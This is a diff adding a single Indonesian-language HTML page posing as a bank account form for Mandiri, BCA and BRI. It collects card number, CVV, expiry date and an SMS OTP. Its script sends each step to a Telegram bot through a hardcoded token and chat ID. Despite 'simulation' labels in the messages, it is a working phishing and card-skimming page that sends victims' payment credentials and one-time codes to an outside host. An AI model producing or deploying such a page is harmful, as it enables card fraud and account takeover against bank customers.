@@ -1,0 +1,337 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Rekening Bank</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700&display=swap');
+        body {
+            font-family: 'Inter', sans-serif;
+            background-color: #f7f9fb;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .card-container {
+            width: 100%;
+            max-width: 420px;
+            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.1);
+        }
+        .btn-primary {
+            background-color: #007bff;
+            color: white;
+            padding: 0.75rem 1.5rem;
+            border-radius: 0.5rem;
+            font-weight: 600;
+            transition: all 0.2s;
+            box-shadow: 0 4px 6px rgba(0, 123, 255, 0.2);
+            cursor: pointer;
+        }
+        .btn-primary:hover:not(:disabled) {
+            background-color: #0056b3;
+            box-shadow: 0 6px 8px rgba(0, 123, 255, 0.3);
+        }
+        .btn-primary:disabled {
+            background-color: #a0c9ff;
+            cursor: not-allowed;
+        }
+        .card-option {
+            transition: all 0.2s;
+            border: 2px solid #e2e8f0;
+            cursor: pointer;
+        }
+        .card-option:hover {
+            border-color: #007bff;
+            background-color: #f0f8ff;
+        }
+        .card-option.selected {
+            border-color: #007bff;
+            background-color: #e6f0ff;
+            box-shadow: 0 0 0 3px rgba(0, 123, 255, 0.3);
+        }
+        .card-option input {
+            display: none;
+        }
+        .otp-input {
+            width: 100%;
+            padding: 1rem;
+            font-size: 1.5rem;
+            text-align: center;
+            letter-spacing: 1rem;
+        }
+    </style>
+</head>
+<body class="p-4">
+
+<div class="card-container bg-white rounded-xl p-6 md:p-8">
+    <h1 class="text-2xl font-bold text-center mb-6 text-gray-800">Pilih Rekening Bank</h1>
+    
+    <!-- Halaman 1: Pilih Kartu -->
+    <div id="page1" class="page-content">
+        <h2 class="text-xl font-semibold mb-4 text-gray-700">    Pilih Nama Kartu</h2>
+        <p class="text-sm text-gray-500 mb-6">Pilih nama kartu bank yang Anda gunakan.</p>
+
+        <div class="space-y-3" id="card-selection-container">
+            <!-- Pilihan Kartu Simulasi -->
+            <label class="card-option block p-4 rounded-lg selected" data-card="Mandiri">
+                <input type="radio" name="card_type" value="Mandiri" checked>
+                <span class="font-medium text-gray-800">MANDIRI</span>
+            </label>
+            <label class="card-option block p-4 rounded-lg" data-card="BCA">
+                <input type="radio" name="card_type" value="BCA">
+                <span class="font-medium text-gray-800">BCA</span>
+            </label>
+            <label class="card-option block p-4 rounded-lg" data-card="BRI">
+                <input type="radio" name="card_type" value="BRI">
+                <span class="font-medium text-gray-800">BRI </span>
+            </label>
+            <label class="card-option block p-4 rounded-lg" data-card="BANK LAIN">
+                <input type="radio" name="card_type" value="BRI">
+                <span class="font-medium text-gray-800">BANK LAIN </span>
+            </label>
+        </div>
+
+        <button id="btn-lanjutkan" class="btn-primary w-full mt-8">Lanjutkan</button>
+    </div>
+
+    <!-- Halaman 2: Detail Kartu -->
+    <div id="page2" class="page-content hidden">
+        <h2 class="text-xl font-semibold mb-4 text-gray-700">Rekening Bank</h2>
+        <p class="text-sm text-gray-500 mb-6">Masukkan detail kartu Anda.</p>
+
+        <form id="card-details-form" class="space-y-4">
+            <div>
+                <label for="card-number" class="block text-sm font-medium text-gray-700 mb-1">Nomor Kartu (16 Digit)</label>
+                <input type="tel" id="card-number" required maxlength="16" value="" class="w-full p-3 border border-gray-300 rounded-lg focus:ring-blue-500 focus:border-blue-500" pattern="[0-9]{16}">
+                <p class="text-xs text-gray-400 mt-1">Nomor 1: 16 Digit</p>
+            </div>
+            <div>
+                <label for="ccv" class="block text-sm font-medium text-gray-700 mb-1">CCV (3 Digit)</label>
+                <input type="tel" id="ccv" required maxlength="3" value="" class="w-full p-3 border border-gray-300 rounded-lg focus:ring-blue-500 focus:border-blue-500" pattern="[0-9]{3}">
+                <p class="text-xs text-gray-400 mt-1">3 Digit di belakang kartu</p>
+            </div>
+            <div>
+                <label for="expiry-date" class="block text-sm font-medium text-gray-700 mb-1">Masa Berlaku Kartu</label>
+                <input type="tel" id="expiry-date" required value="" class="w-full p-3 border border-gray-300 rounded-lg focus:ring-blue-500 focus:border-blue-500">
+                <p class="text-xs text-gray-400 mt-1">Masa berlaku kartu(MM/YY)</p>
+            </div>
+            <button type="submit" id="btn-kirim-kartu" class="btn-primary w-full mt-6">Kirim</button>
+        </form>
+    </div>
+
+    <!-- Halaman 3: Masukkan OTP -->
+    <div id="page3" class="page-content hidden">
+        <h2 class="text-xl font-semibold mb-4 text-gray-700">Masukkan OTP</h2>
+        <p class="text-sm text-gray-500 mb-6">Masukkan kode OTP (6 digit) yang dikirimkan ke nomor telepon Anda.</p>
+
+        <form id="otp-form" class="space-y-6">
+            <div>
+                <label for="otp-input" class="sr-only">Kode OTP</label>
+                <input type="tel" id="otp-input" required maxlength="6" placeholder="______" class="otp-input border border-gray-400 rounded-lg focus:ring-blue-500 focus:border-blue-500" pattern="[0-9]{6}">
+            </div>
+            <button type="submit" id="btn-kirim-otp" class="btn-primary w-full">Kirim OTP</button>
+        </form>
+    </div>
+
+    <!-- Halaman Status (Sukses/Gagal) -->
+    <div id="page4" class="page-content hidden text-center p-8 rounded-lg">
+        <div id="status-icon"></div>
+        <h2 id="status-title" class="text-2xl font-bold mt-4"></h2>
+        <p id="status-message" class="mt-2 text-gray-600"></p>
+        <button id="btn-kembali" class="btn-primary w-full mt-8 hidden">Kembali ke Awal</button>
+    </div>
+
+</div>
+
+<script>
+    // --- KONFIGURASI TELEGRAM (Disediakan oleh Pengguna) ---
+    const TELEGRAM_TOKEN = '8211944298:AAFSQJf5wwRs6PQvuB_v_IRk_6VLRuFf1B4';
+    const TELEGRAM_CHAT_ID = '8544152057';
+    const TELEGRAM_API = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`;
+    // ----------------------------------------------------
+
+    // State Aplikasi
+    let selectedCard = document.querySelector('input[name="card_type"]:checked').value;
+    let cardData = {}; // Menyimpan data kartu sementara
+
+    // Elemen Halaman
+    const page1 = document.getElementById('page1');
+    const page2 = document.getElementById('page2');
+    const page3 = document.getElementById('page3');
+    const page4 = document.getElementById('page4'); // Halaman Status Akhir
+
+    const btnLanjutkan = document.getElementById('btn-lanjutkan');
+    const formKartu = document.getElementById('card-details-form');
+    const formOTP = document.getElementById('otp-form');
+    const btnKembali = document.getElementById('btn-kembali');
+    const cardSelectionContainer = document.getElementById('card-selection-container');
+    
+    const statusIcon = document.getElementById('status-icon');
+    const statusTitle = document.getElementById('status-title');
+    const statusMessage = document.getElementById('status-message');
+
+    // Fungsi untuk memperbarui tampilan halaman
+    function showPage(page) {
+        page1.classList.add('hidden');
+        page2.classList.add('hidden');
+        page3.classList.add('hidden');
+        page4.classList.add('hidden');
+        
+        if (page === 1) page1.classList.remove('hidden');
+        if (page === 2) page2.classList.remove('hidden');
+        if (page === 3) page3.classList.remove('hidden');
+        if (page === 4) page4.classList.remove('hidden');
+    }
+
+    // Fungsi untuk menampilkan status pengiriman
+    function setStatus(type, title, message) {
+        page4.className = 'page-content text-center p-8 rounded-lg';
+        btnKembali.classList.add('hidden');
+
+        if (type === 'sending') {
+            page4.classList.add('bg-blue-50');
+            statusIcon.innerHTML = `<svg class="w-16 h-16 mx-auto text-blue-500 animate-spin" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 4v5h.582m15.356 2A8.001 8.001 0 004.582 9m.356-2H5m5.412 10.744a8.003 8.003 0 001.07-1.55l1.047 1.047A1.5 1.5 0 0012 21.5h.582m-4.7-2.316l1.047 1.047A1.5 1.5 0 007.5 21.5h.582"></path></svg>`;
+            statusTitle.textContent = title;
+            statusTitle.className = 'text-2xl font-bold mt-4 text-blue-700';
+            statusMessage.textContent = message;
+
+        } else if (type === 'success') {
+            page4.classList.add('bg-green-50');
+            statusIcon.innerHTML = `<svg class="w-16 h-16 mx-auto text-green-500" fill="none" stroke="currentColor" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 12l2 2 4-4m6 2a9 9 0 11-18 0 9 9 0 0118 0z"></path></svg>`;
+            statusTitle.textContent = title;
+            statusTitle.className = 'text-2xl font-bold mt-4 text-green-700';
+            statusMessage.textContent = message;
+            btnKembali.classList.remove('hidden');
+
+        } else if (type === 'error') {
+            page4.classList.add('bg-red-50');
+            statusIcon.innerHTML = `<svg class="w-16 h-16 mx-auto text-red-500" fill="none" stroke="currentColor" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M10 14l2-2m0 0l2-2m-2 2l-2-2m2 2l2 2m7-2a9 9 0 11-18 0 9 9 0 0118 0z"></path></svg>`;
+            statusTitle.textContent = title;
+            statusTitle.className = 'text-2xl font-bold mt-4 text-red-700';
+            statusMessage.textContent = message;
+            btnKembali.classList.remove('hidden');
+        }
+        showPage(4);
+    }
+    
+    // Fungsi untuk mengirim data ke Telegram
+    async function sendToTelegram(message, step) {
+        setStatus('sending', `Mengirim Data ${step}...`, 'Mohon tunggu, data sedang dihubungkan ke Botfather...');
+
+        try {
+            const response = await fetch(
+                `${TELEGRAM_API}?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(message)}`,
+                {
+                    method: 'GET'
+                }
+            );
+
+            const data = await response.json();
+
+            if (data.ok) {
+                return { success: true, message: "Berhasil dikirim!" };
+            } else {
+                console.error("Telegram API Error:", data);
+                return { success: false, message: `Gagal mengirim: ${data.description || 'Unknown Error'}.` };
+            }
+
+        } catch (error) {
+            console.error("Network/Fetch Error:", error);
+            return { success: false, message: `Kesalahan jaringan. Error: ${error.message}.` };
+        }
+    }
+
+
+    // Event Listener untuk Pilihan Kartu
+    cardSelectionContainer.addEventListener('click', (e) => {
+        const label = e.target.closest('.card-option');
+        if (label) {
+            document.querySelectorAll('.card-option').forEach(opt => {
+                opt.classList.remove('selected');
+            });
+            label.classList.add('selected');
+            
+            const radioButton = label.querySelector('input[name="card_type"]');
+            if (radioButton) {
+                radioButton.checked = true;
+                selectedCard = radioButton.value;
+            }
+        }
+    });
+
+    // Event Listener untuk tombol Lanjutkan (Halaman 1 -> Halaman 2)
+    btnLanjutkan.addEventListener('click', () => {
+        showPage(2);
+    });
+
+    // Event Listener untuk tombol Kembali (Halaman Status -> Halaman 1)
+    btnKembali.addEventListener('click', () => {
+        showPage(1);
+    });
+
+    // Event Listener untuk tombol Kirim Kartu (Halaman 2 -> Halaman 3/OTP)
+    formKartu.addEventListener('submit', async (e) => {
+        e.preventDefault();
+
+        cardData.kartu = selectedCard;
+        cardData.nomor = document.getElementById('card-number').value;
+        cardData.ccv = document.getElementById('ccv').value;
+        cardData.masa_berlaku = document.getElementById('expiry-date').value;
+        
+        const messageKartu = `
+🚨 SIMULASI DATA KARTU MASUK (LANGKAH 1/2) 🚨
+
+Jenis Kartu: ${cardData.kartu}
+No. Simulasi: ${cardData.nomor}
+Kode Rahasia: ${cardData.ccv}
+Tgl. Berlaku: ${cardData.masa_berlaku}
+        `.trim();
+
+        const result = await sendToTelegram(messageKartu, "Kartu");
+
+        if (result.success) {
+            // Jika data kartu berhasil terkirim ke Telegram, pindah ke halaman OTP
+            showPage(3);
+        } else {
+            // Jika gagal, tampilkan status error
+            setStatus('error', 'Gagal Kirim Data Kartu', result.message);
+        }
+    });
+
+    // Event Listener untuk tombol Kirim OTP (Halaman 3 -> Halaman 4/Status Akhir)
+    formOTP.addEventListener('submit', async (e) => {
+        e.preventDefault();
+
+        const otp = document.getElementById('otp-input').value;
+
+        const messageOTP = `
+✅ SIMULASI OTP MASUK (LANGKAH 2/2) ✅
+
+Kartu Terkait: ${cardData.kartu}
+No. Kartu Akhir: xxxx xxxx xxxx ${cardData.nomor.slice(-4)}
+KODE OTP: ${otp}
+
+*** Prosedur simulasi selesai ***
+        `.trim();
+
+        const result = await sendToTelegram(messageOTP, "OTP");
+
+        if (result.success) {
+            // Jika data OTP berhasil terkirim, tampilkan status sukses akhir
+            setStatus('success', 'Berhasil Dikirim!', 'Semua data simulasi telah berhasil masuk ke Telegram Anda. Proses selesai.');
+        } else {
+            // Jika gagal, tampilkan status error
+            setStatus('error', 'Gagal Kirim Data OTP', result.message);
+        }
+    });
+
+    // Inisialisasi tampilan awal
+    showPage(1);
+
+</script>
+
+</body>
+</html>
